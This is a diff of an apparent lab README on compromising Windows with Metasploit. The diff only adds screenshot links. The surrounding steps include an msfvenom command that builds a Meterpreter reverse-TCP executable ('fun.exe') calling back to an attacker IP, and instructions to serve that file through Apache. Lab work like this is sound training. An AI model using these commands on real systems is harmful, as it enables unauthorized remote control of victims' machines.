@@ -1,4 +1,4 @@
-# Compromising-windows-using-Metasploit
+<img width="690" height="107" alt="Screenshot 2026-12-04 231853" src="https://github.com/user-attachments/assets/9441e4dd-7c2f-4514-ae53-42b26899c30c" /># Compromising-windows-using-Metasploit
 Compromising windows using Metasploit
 # Metasploit
 Compromising windows using Metasploit
@@ -25,16 +25,20 @@ Open terminal and try execute some kali linux commands
 
 Find the attackers ip address using ifconfig
 ## OUTPUT:
+<img width="815" height="345" alt="Screenshot 2026-12-04 231749" src="https://github.com/user-attachments/assets/c3926446-2cc6-4b20-804d-2e98b0bbaaf9" />
 
 
 
 Create a malicious executable file fun.exe using msfvenom command
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
 ## OUTPUT:
+<img width="802" height="116" alt="Screenshot 2026-12-04 231810" src="https://github.com/user-attachments/assets/d8b15069-c14b-47d1-8f1f-2ca624a6c8e2" />
 
 
 copy the fun.exe into the apache /var/www/html folder
 ## OUTPUT:
+
+<img width="802" height="116" alt="Screenshot 2026-12-04 231810" src="https://github.com/user-attachments/assets/d8b15069-c14b-47d1-8f1f-2ca624a6c8e2" />
 
 
 Start apache server
